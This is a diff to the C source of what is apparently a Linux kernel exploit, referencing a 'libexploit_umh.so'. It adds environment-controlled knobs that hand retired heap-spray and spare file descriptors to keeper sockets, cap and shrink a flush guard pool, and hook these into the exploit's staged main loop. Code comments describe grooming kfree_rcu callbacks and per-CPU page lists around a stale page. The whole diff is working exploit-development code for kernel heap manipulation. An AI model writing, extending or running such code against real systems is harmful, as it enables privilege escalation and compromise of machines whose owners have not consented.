@@ -588,6 +588,89 @@ static struct sock_filter *step_build_filter2(unsigned int pay_count,
 
 /* ------------------------------------------------------- kmalloc-512 drain */
 
+/* ---------------------------------------------------------------------------
+ * lhasa100 fd watch-dog (port-B wave 2): retired/spare fd handoff to the
+ * keeper sockets, a flush-pool bump cap, and shrink-on-restore.  Each knob
+ * defaults to the current behaviour (inert); set the env to enable.  Decoded
+ * from lhasa100 libexploit_umh.so config fn 0x1516c (FD_WD_CFG log).
+ * ------------------------------------------------------------------------ */
+static int g_fd_spares_to_keeper;
+static int g_fd_retired_to_keeper;
+static unsigned int g_fd_flush_bump_cap = 32768U;
+static int g_fd_shrink_restore = 1;
+static unsigned long g_fd_spares_max = 16384UL;
+static bool g_fd_wd_config_done;
+
+static void full_fd_wd_init(void)
+{
+	const char *e;
+
+	if (g_fd_wd_config_done)
+		return;
+	g_fd_wd_config_done = true;
+	e = getenv("FD_SPARES_TO_KEEPER");
+	if (e != NULL && e[0] != '\0')
+		g_fd_spares_to_keeper = atoi(e) != 0;
+	e = getenv("FD_RETIRED_TO_KEEPER");
+	if (e != NULL && e[0] != '\0')
+		g_fd_retired_to_keeper = atoi(e) != 0;
+	e = getenv("FD_FLUSH_BUMP_CAP");
+	if (e != NULL && e[0] != '\0') {
+		unsigned long v = strtoul(e, NULL, 0);
+
+		if (v > 0UL) {
+			if (v < 16384UL)
+				v = 16384UL;
+			if (v > 32768UL)
+				v = 32768UL;
+			g_fd_flush_bump_cap = (unsigned int)v;
+		}
+	}
+	e = getenv("FD_FLUSH_SHRINK_ON_RESTORE");
+	if (e != NULL && e[0] != '\0')
+		g_fd_shrink_restore = atoi(e) != 0;
+	e = getenv("SPARES_MAX");
+	if (e != NULL && e[0] != '\0')
+		g_fd_spares_max = strtoul(e, NULL, 0);
+	fprintf(stderr,
+		"FD_WD_CFG spares_to_keeper=%d retired_to_keeper=%d "
+		"flush_bump_cap=%u shrink_restore=%d spares_max=%lu\n",
+		g_fd_spares_to_keeper, g_fd_retired_to_keeper,
+		g_fd_flush_bump_cap, g_fd_shrink_restore,
+		g_fd_spares_max);
+}
+
+/* FD_WD_OFFLOAD: offload the predrain spare fds.  When FD_SPARES_TO_KEEPER
+ * is on, the first SPARES_MAX spares are handed to the keeper sockets and
+ * the remainder is closed; otherwise every spare is closed as before. */
+static void fd_wd_offload_spares(int *spares, unsigned int nspares)
+{
+	unsigned int held = 0U, closed = 0U, keep, i;
+
+	if (spares == NULL || nspares == 0U)
+		return;
+	if (g_fd_spares_to_keeper) {
+		keep = nspares;
+		if (g_fd_spares_max > 0UL &&
+		    nspares > (unsigned int)g_fd_spares_max)
+			keep = (unsigned int)g_fd_spares_max;
+		if (keeper_hold_fds(spares, keep))
+			held = keep;
+		for (i = keep; i < nspares; i++)
+			if (spares[i] >= 0) {
+				(void)close(spares[i]);
+				closed++;
+			}
+		fprintf(stderr,
+			"FD_WD_OFFLOAD tag=spares count=%u held=%u closed=%u\n",
+			nspares, held, closed);
+		return;
+	}
+	for (i = 0; i < nspares; i++)
+		if (spares[i] >= 0)
+			(void)close(spares[i]);
+}
+
 struct predrain_ctx {
 	int *fds;
 	unsigned int n;
@@ -660,9 +743,7 @@ static void predrain_destroy(struct predrain_ctx *pc)
 	}
 	pc->n = 0;
 	if (pc->spares) {
-		for (i = 0; i < pc->nspares; i++)
-			if (pc->spares[i] >= 0)
-				close(pc->spares[i]);
+		fd_wd_offload_spares(pc->spares, pc->nspares);
 		free(pc->spares);
 		pc->spares = NULL;
 	}
@@ -1066,6 +1147,24 @@ static void full_close_fds_parallel(int *fds, unsigned int count)
 			"BC_OVERLAP_SWEEP slot=%u rc=0 flush=%u arm_failed=%d\n",
 			n, count, spawn_errno != 0 ? 1 : 0);
 }
+/* FD_WD_DRAIN: dispose a retired spray batch.  When FD_RETIRED_TO_KEEPER
+ * is on the batch is handed to the keeper sockets (kept alive, avoiding the
+ * RCU close flood); otherwise it is closed (in parallel when
+ * FAST_CLOSE_THREADS is on).  Reports held and total on the keeper path. */
+static void fd_wd_dispose_retired(int *fds, unsigned int count)
+{
+	unsigned int held = 0U;
+
+	if (fds == NULL || count == 0U)
+		return;
+	if (g_fd_retired_to_keeper) {
+		if (keeper_hold_fds(fds, count))
+			held = count;
+		fprintf(stderr, "FD_WD_DRAIN held=%u total=%u\n", held, count);
+		return;
+	}
+	full_close_fds_parallel(fds, count);
+}
 /* Keep retired safe-miss spray batches alive for the whole chain: closing
  * them queues tens of thousands of kfree_rcu(txopt) callbacks whose later
  * bulk frees can flood q_cpu PCP and bury the next slot's stale page. */
@@ -1100,8 +1199,8 @@ static void spray_close_all(void)
 		spray_fds_live = false;
 	}
 	if (retired_spray_fds != NULL) {
-		full_close_fds_parallel(retired_spray_fds,
-					(unsigned int)retired_spray_count);
+		fd_wd_dispose_retired(retired_spray_fds,
+				     (unsigned int)retired_spray_count);
 		free(retired_spray_fds);
 		retired_spray_fds = NULL;
 		retired_spray_count = 0;
@@ -1149,9 +1248,14 @@ static int spray_prepare(const int reclaim_cpus[FULL_RECLAIM_CPU_COUNT])
 			size_t drop = excess > retired_spray_count ?
 				retired_spray_count : excess;
 
-			for (i = 0; i < drop; i++)
-				if (retired_spray_fds[i] >= 0)
-					(void)close(retired_spray_fds[i]);
+			if (g_fd_retired_to_keeper) {
+				fd_wd_dispose_retired(retired_spray_fds,
+						     (unsigned int)drop);
+			} else {
+				for (i = 0; i < drop; i++)
+					if (retired_spray_fds[i] >= 0)
+						(void)close(retired_spray_fds[i]);
+			}
 			if (retired_spray_count > drop)
 				memmove(retired_spray_fds,
 					retired_spray_fds + drop,
@@ -1964,13 +2068,61 @@ static unsigned int g_flush_live_start;
 static void bump_flush_pool(void)
 {
 	unsigned int next = g_flush_wanted * 2U;
+	unsigned int cap = g_fd_flush_bump_cap;
 
-	if (next > FULL_FLUSH_GUARD_MAX)
-		next = FULL_FLUSH_GUARD_MAX;
+	if (cap == 0U || cap > FULL_FLUSH_GUARD_MAX)
+		cap = FULL_FLUSH_GUARD_MAX;
+	if (next > cap) {
+		next = cap;
+		if (cap < FULL_FLUSH_GUARD_MAX)
+			fprintf(stderr,
+				"FD_WD_FLUSH_BUMP_CAP cap=%u wanted=%u (no growth)\n",
+				cap, g_flush_wanted);
+	}
 	if (next != g_flush_wanted) {
 		g_flush_wanted = next;
 		fprintf(stderr, "FLUSH_POOL_BUMP wanted=%u\n", g_flush_wanted);
 	}
+}
+
+/* lhasa100 FD_WD_FLUSH_SHRINK / FD_FLUSH_SHRINK_ON_RESTORE: shrink the guard
+ * pool back to the base size once a stage has succeeded.  Only acts when the
+ * pool was grown by bump_flush_pool.  The armed remainder is drained first;
+ * a too-small (pinned) pool or a failed drain is reported and skipped. */
+static int full_fd_wd_shrink_flush(void)
+{
+	unsigned int from, to, armed_was;
+	int err;
+
+	if (!g_fd_shrink_restore)
+		return 0;
+	if (g_flush_pool == NULL || g_flush_pool_count == 0U)
+		return 0;
+	from = g_flush_wanted;
+	to = FULL_FLUSH_GUARD_COUNT;
+	if (to >= from)
+		return 0;
+	if (g_flush_pool_count < to) {
+		fprintf(stderr, "FD_WD_FLUSH_SHRINK_FAIL reason=pin\n");
+		return 0;
+	}
+	armed_was = g_flush_armed;
+	if (g_flush_armed > 0U) {
+		err = full_drain_guards(g_flush_pool, g_flush_live_start,
+				       g_flush_armed);
+		if (err != 0) {
+			fprintf(stderr,
+				"FD_WD_FLUSH_SHRINK_FAIL reason=drain rc=%d\n",
+				err);
+			return err;
+		}
+		g_flush_armed = 0U;
+		g_flush_live_start = 0U;
+	}
+	g_flush_wanted = to;
+	fprintf(stderr, "FD_WD_FLUSH_SHRINK from=%u to=%u armed_was=%u\n",
+		from, to, armed_was);
+	return 0;
 }
 #define FLUSH_POOL_CHUNK 8192U
 
@@ -3890,6 +4042,7 @@ int main(int argc, char **argv)
 	}
 	install_signal_handlers();
 	full_bc_config_init();
+	full_fd_wd_init();
 	global_deadline_ns = monotonic_ns() + UINT64_C(1800000000000);
 	if (selftest) {
 		if (map_work_pages() != 0)
@@ -4213,6 +4366,7 @@ int main(int argc, char **argv)
 						done_b = false;
 					} else if (done_b) {
 						decoy_dispose_after_purge(&stage.decoys);
+						(void)full_fd_wd_shrink_flush();
 					}
 				}
 			}
@@ -4283,6 +4437,7 @@ stage_b_done:;
 					}
 					if (marker_seen) {
 						decoy_dispose_after_purge(&stage.decoys);
+						(void)full_fd_wd_shrink_flush();
 						break;
 					}
 					fprintf(stderr,
